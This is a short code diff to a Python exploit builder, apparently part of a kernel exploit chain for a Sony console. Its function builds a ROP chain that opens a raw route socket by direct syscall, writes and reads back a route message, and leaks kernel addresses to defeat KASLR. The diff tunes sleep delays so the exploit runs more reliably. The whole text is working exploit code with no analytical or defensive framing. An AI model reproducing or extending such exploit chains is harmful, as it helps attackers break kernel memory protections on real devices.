@@ -14,6 +14,9 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     """
     r = Rop(N, LC, LK_base, base)
 
+    # Let kernel state settle after the TCP pivot before opening a route socket
+    r.sleep(300000)
+
     # ── Route socket via raw LK_SOCKET syscall ──
     # LK_SOCKET(domain, type, proto) — 3 args only, no Sony wrapper
     r.set_args(AF_ROUTE, SOCK_RAW, 0)
@@ -30,8 +33,8 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.pop_rsi(0)
     r.call_lk('write')
 
-    # usleep(100ms) — let kernel process the route lookup
-    r.sleep(100000)
+    # usleep(200ms) — let kernel process the route lookup
+    r.sleep(200000)
 
     # read(route_fd, rtm_buf, 0x1EF) — same buffer
     t_r = r.target()
